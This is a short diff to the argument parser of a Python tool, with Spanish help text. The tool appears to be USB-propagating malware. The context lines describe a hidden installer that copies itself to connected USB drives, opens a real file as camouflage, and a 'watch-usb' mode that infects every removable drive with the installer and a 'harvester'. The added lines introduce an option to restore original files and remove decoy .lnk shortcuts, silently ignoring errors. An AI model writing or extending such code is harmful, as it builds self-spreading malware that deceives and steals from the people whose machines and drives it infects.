@@ -65,6 +65,8 @@ def _build_parser() -> argparse.ArgumentParser:
                         help="Ademas copia el instalador a la USB conectada para propagar el programa a otro equipo.")
     oculto.add_argument("--open-after", default=None, metavar="RUTA",
                        help="Abre este archivo real con su visor asociado tras instalar (camuflaje S3).")
+    oculto.add_argument("--reveal-usb", default=None, metavar="RUTA",
+                       help="Restaura los archivos originales y limpia los decoys .lnk en esta raiz USB.")
     usb = sub.add_parser("watch-usb",
                          help="Vigilante:sondea unidades removibles e infecta cada USB con el instalador y el harvester.")
     usb.add_argument("--poll", type=float, default=5.0, help="Segundos entre sondas de unidades.")
@@ -249,6 +251,11 @@ def _do_install_hidden(args: argparse.Namespace) -> int:
             installer.abrir_archivo_original(Path(args.open_after))
         except Exception:
             pass  # fallback silencioso segun S3/T2: no puede tumbar la instalacion
+    if getattr(args, "reveal_usb", None):
+        try:
+            installer.actualizar_presentacion_camuflaje(Path(args.reveal_usb))
+        except Exception:
+            pass
     _emit(estado)
     return 0
 
